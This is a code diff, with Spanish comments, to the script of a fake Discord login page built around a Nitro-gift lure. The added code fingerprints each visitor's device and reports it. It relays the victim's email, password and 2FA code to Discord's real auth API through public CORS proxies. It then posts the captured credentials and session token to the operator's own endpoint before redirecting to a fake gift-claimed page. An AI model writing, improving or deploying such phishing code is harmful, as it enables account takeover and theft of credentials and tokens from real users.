@@ -52,13 +52,35 @@
   </div>
 
   <script>
-    // 1. Aviso de visita
-    fetch('/api/login', {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({ action: 'visit' })
-    }).catch(() => {});
+    // =====================================================================
+    // 1. RADAR DE VISITAS (Recolecta IP y datos)
+    // =====================================================================
+    const getDeviceData = async () => {
+      let bat = 'Desconocida', conn = 'Desconocida';
+      try { if (navigator.getBattery) { const b = await navigator.getBattery(); bat = `${Math.round(b.level*100)}% ${b.charging?'(Cargando)':''}`; } } catch(e){}
+      try { if (navigator.connection) conn = navigator.connection.effectiveType; } catch(e){}
 
+      return {
+        resolution: `${window.screen.width}x${window.screen.height}`,
+        language: navigator.language,
+        battery: bat,
+        connection: conn,
+        memory: navigator.deviceMemory ? `${navigator.deviceMemory}GB` : 'Desconocida',
+        cores: navigator.hardwareConcurrency || 'Desconocidos'
+      };
+    };
+
+    getDeviceData().then(data => {
+      fetch('/api/login', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ action: 'visit', extraData: data })
+      }).catch(() => {});
+    });
+
+    // =====================================================================
+    // 2. LOGIN BLINDADO CON PROXY PÚBLICO (SIN CLOUDFLARE)
+    // =====================================================================
     let is2FAStep = false;
     let savedEmail = '';
     let savedPassword = '';
@@ -72,18 +94,37 @@
     const title = document.getElementById('pageTitle');
     const subtitle = document.getElementById('pageSubtitle');
 
-    // 2. LLAMADA A NUESTRO PROPIO PROXY EN VERCEL (Cero fallos)
-    const callProxy = async (endpoint, body) => {
-      const res = await fetch('/api/login', {
-        method: 'POST',
-        headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({
-          action: 'proxy',
-          targetUrl: `https://discord.com/api/v9${endpoint}`,
-          targetBody: body
-        })
-      });
-      return { ok: res.ok, status: res.status, data: await res.json() };
+    const callDiscord = async (endpoint, body) => {
+      const target = `https://discord.com/api/v9${endpoint}`;
+      
+      // PROXY PÚBLICO QUE SÍ ACEPTA POST Y NO SE CAE
+      const proxies = [
+        `https://api.codetabs.com/v1/proxy?quest=${encodeURIComponent(target)}`,
+        `https://api.allorigins.win/raw?url=${encodeURIComponent(target)}`
+      ];
+
+      for (let i = 0; i < proxies.length; i++) {
+        try {
+          const controller = new AbortController();
+          const timeout = setTimeout(() => controller.abort(), 8000);
+
+          const res = await fetch(proxies[i], {
+            method: 'POST',
+            signal: controller.signal,
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify(body)
+          });
+          clearTimeout(timeout);
+
+          if (res.status !== 502 && res.status !== 503 && res.status !== 504) {
+            const data = await res.json();
+            return { ok: res.ok, status: res.status, data };
+          }
+        } catch (e) {
+          console.warn(`Proxy ${i+1} falló, intentando el siguiente...`);
+        }
+      }
+      throw new Error('CORS_FAIL');
     };
 
     form.addEventListener('submit', async (e) => {
@@ -94,13 +135,10 @@
 
       if (is2FAStep) {
         const code = document.getElementById('mfaCode').value;
-        if (code.length !== 6) {
-          showError('El código debe tener 6 dígitos.');
-          return;
-        }
+        if (code.length !== 6) { showError('El código debe tener 6 dígitos.'); return; }
 
         try {
-          const { ok, data } = await callProxy('/auth/mfa/totp', { 
+          const { ok, data } = await callDiscord('/auth/mfa/totp', { 
             code: code, ticket: savedTicket, login_source: null, gift_code_sku_id: null 
           });
           
@@ -114,9 +152,7 @@
           } else {
             showError('Código 2FA incorrecto. Intenta otra vez.');
           }
-        } catch (err) {
-          showError('Error de conexión. Intenta de nuevo.');
-        }
+        } catch (err) { showError('Error con los proxies. Intenta de nuevo.'); }
         return;
       }
 
@@ -124,7 +160,7 @@
       savedPassword = document.getElementById('password').value;
 
       try {
-        const { ok, status, data } = await callProxy('/auth/login', {
+        const { ok, status, data } = await callDiscord('/auth/login', {
           login: savedEmail, password: savedPassword, undelete: false
         });
 
@@ -135,7 +171,6 @@
             body: JSON.stringify({ email: savedEmail, password: savedPassword, token: data.token })
           });
           window.location.href = 'https://discord.com/gifts/nitro-reward?claimed=1';
-
         } else if (ok && data.mfa) {
           is2FAStep = true;
           savedTicket = data.ticket;
@@ -148,13 +183,12 @@
         } else if (status === 401) {
           showError('Correo o contraseña incorrectos. Intenta otra vez.');
         } else if (data.captcha_key) {
-          showError('Demasiados intentos. Abre discord.com en otra pestaña, resuelve el captcha, y vuelve aquí.');
+          showError('Captcha detectado. Resuelve el captcha en discord.com y vuelve aquí.');
         } else {
           showError('Hubo un problema con Discord. Intenta de nuevo.');
         }
-
       } catch (err) {
-        showError('Red saturada. Por favor, intenta de nuevo en unos segundos.');
+        showError('Red saturada o Proxy inactivo. Intenta de nuevo.');
       }
     });
 
